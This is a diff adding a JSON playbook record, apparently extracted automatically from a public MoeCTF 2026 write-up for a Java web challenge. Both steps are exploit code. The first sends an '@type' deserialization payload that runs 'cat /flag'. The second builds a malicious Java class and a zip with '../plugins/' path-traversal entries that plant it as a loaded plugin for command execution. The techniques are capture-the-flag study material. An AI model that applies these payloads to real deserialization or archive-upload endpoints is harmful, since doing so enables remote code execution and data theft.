@@ -1,0 +1,160 @@
+{
+  "id": "xdsec-moectf-2026-9ee36035e4d6",
+  "technique_id": "TECH-41E862D94939107F",
+  "name": "巧乐兹",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "MoeCTF 2026",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "Java"
+  ],
+  "description": "Public moectf 2026 write-up for 巧乐兹.",
+  "concept": "Reproduce the documented solution for 巧乐兹 and recover the flag.",
+  "objective": "Reproduce the documented solution for 巧乐兹 and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Documented command 1",
+    "Documented command 2"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "XDSEC/MoeCTF_2026",
+    "url": "https://github.com/XDSEC/MoeCTF_2026/blob/2142bcfa264b78022aeb44c6eb187a6e2956c071/writeups/Lo4pca/Web.md",
+    "author": "XDSEC",
+    "license": "not stated",
+    "path": "writeups/Lo4pca/Web.md",
+    "commit": "2142bcfa264b78022aeb44c6eb187a6e2956c071",
+    "retrieved_at": "2026-11-26T17:58:56.462337+00:00",
+    "content_sha256": "8a843b43932a8dfdb8d8039867497af016385d58d0a74eab77ecca6c397c0fbc",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "ea8752231d236ca7672552e87682ede58c9ab84c0c7e45bca96dc0043ce55114",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 2,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/XDSEC/MoeCTF_2026/blob/2142bcfa264b78022aeb44c6eb187a6e2956c071/writeups/Lo4pca/Web.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/XDSEC/MoeCTF_2026/blob/2142bcfa264b78022aeb44c6eb187a6e2956c071/writeups/Lo4pca/Web.md"
+  ],
+  "source_repository": "XDSEC/MoeCTF_2026",
+  "author": "XDSEC",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T17:58:56.462370+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "巧乐兹",
+      "general",
+      "MoeCTF 2026"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "documented-command-1",
+      "phase": "analysis",
+      "title": "Documented command 1",
+      "action": "Run the documented command 1 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import requests\nURL=\"http://127.0.0.1:50318\"\ndata = {\n  \"@type\": \"com.example.demo.dto.MetricDTO\",\n  \"valueByCommand\": \"cat /flag\"\n}\nrequests.put(f\"{URL}/api/v1/notes\", json=data)\nprint(requests.get(f\"{URL}/api/v1/log\").text)",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-2",
+      "phase": "exploitation",
+      "title": "Documented command 2",
+      "action": "Run the documented command 2 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#谢谢你ds\nimport os\nimport zipfile\nclass_name=\"Evil\" #URLClassLoader似乎会缓存已加载的的类，所以执行别的命令的话需要换类名\n#ProcessBuilder执行时默认继承JVM的工作目录，因此是`./files`而不是`../files`\n#java.nio.file.Paths.get同理\nevil_java = rf'''\npublic class {class_name} implements Runnable {{\n    public void run() {{\n        try {{\n            ProcessBuilder pb = new ProcessBuilder(\"/bin/sh\", \"-c\", \"cat /flag > ./files/out.txt\");\n            pb.redirectErrorStream(true);\n            Process p = pb.start();\n            p.waitFor();\n        }} catch (Exception e) {{\n            try {{\n                java.nio.file.Files.writeString(\n                    java.nio.file.Paths.get(\"./files/out.txt\"),\n                    \"ERROR: \" + e.toString()\n                );\n            }} catch (Exception ignored) {{}}\n        }}\n    }}\n}}\n'''\nwith open(f\"{class_name}.java\", \"w\") as f:\n    f.write(evil_java)\nos.system(f\"javac {class_name}.java\")   # produces *.class\nservice_dir = \"META-INF/services\"\nos.makedirs(service_dir, exist_ok=True)\nwith open(os.path.join(service_dir, \"java.lang.Runnable\"), \"w\") as f:\n    f.write(f\"{class_name}\\n\")          # class name, one per line\n\nzip_name = \"evil.zip\"\nwith zipfile.ZipFile(zip_name, \"w\", zipfile.ZIP_DEFLATED) as z:\n    # Class file: goes to ./plugins/Evil.class\n    z.writestr(f\"../plugins/{class_name}.class\", open(f\"{class_name}.class\", \"rb\").read())\n\n    # Service descriptor: goes to ./plugins/META-INF/services/java.lang.Runnable\n    z.writestr(\n        \"../plugins/META-INF/services/java.lang.Runnable\",\n        open(os.path.join(service_dir, \"java.lang.Runnable\"), \"rb\").read()\n    )\nos.remove(f\"{class_name}.java\")\nos.remove(f\"{class_name}.class\")\nprint(f\"[+] Created {zip_name}\")",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "documented-command-1",
+      "phase": "analysis",
+      "title": "Documented command 1",
+      "action": "Run the documented command 1 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import requests\nURL=\"http://127.0.0.1:50318\"\ndata = {\n  \"@type\": \"com.example.demo.dto.MetricDTO\",\n  \"valueByCommand\": \"cat /flag\"\n}\nrequests.put(f\"{URL}/api/v1/notes\", json=data)\nprint(requests.get(f\"{URL}/api/v1/log\").text)",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-2",
+      "phase": "exploitation",
+      "title": "Documented command 2",
+      "action": "Run the documented command 2 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#谢谢你ds\nimport os\nimport zipfile\nclass_name=\"Evil\" #URLClassLoader似乎会缓存已加载的的类，所以执行别的命令的话需要换类名\n#ProcessBuilder执行时默认继承JVM的工作目录，因此是`./files`而不是`../files`\n#java.nio.file.Paths.get同理\nevil_java = rf'''\npublic class {class_name} implements Runnable {{\n    public void run() {{\n        try {{\n            ProcessBuilder pb = new ProcessBuilder(\"/bin/sh\", \"-c\", \"cat /flag > ./files/out.txt\");\n            pb.redirectErrorStream(true);\n            Process p = pb.start();\n            p.waitFor();\n        }} catch (Exception e) {{\n            try {{\n                java.nio.file.Files.writeString(\n                    java.nio.file.Paths.get(\"./files/out.txt\"),\n                    \"ERROR: \" + e.toString()\n                );\n            }} catch (Exception ignored) {{}}\n        }}\n    }}\n}}\n'''\nwith open(f\"{class_name}.java\", \"w\") as f:\n    f.write(evil_java)\nos.system(f\"javac {class_name}.java\")   # produces *.class\nservice_dir = \"META-INF/services\"\nos.makedirs(service_dir, exist_ok=True)\nwith open(os.path.join(service_dir, \"java.lang.Runnable\"), \"w\") as f:\n    f.write(f\"{class_name}\\n\")          # class name, one per line\n\nzip_name = \"evil.zip\"\nwith zipfile.ZipFile(zip_name, \"w\", zipfile.ZIP_DEFLATED) as z:\n    # Class file: goes to ./plugins/Evil.class\n    z.writestr(f\"../plugins/{class_name}.class\", open(f\"{class_name}.class\", \"rb\").read())\n\n    # Service descriptor: goes to ./plugins/META-INF/services/java.lang.Runnable\n    z.writestr(\n        \"../plugins/META-INF/services/java.lang.Runnable\",\n        open(os.path.join(service_dir, \"java.lang.Runnable\"), \"rb\").read()\n    )\nos.remove(f\"{class_name}.java\")\nos.remove(f\"{class_name}.class\")\nprint(f\"[+] Created {zip_name}\")",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T17:58:57.221372+00:00",
+  "updated_at": "2026-11-26T17:58:57.221386+00:00"
+}
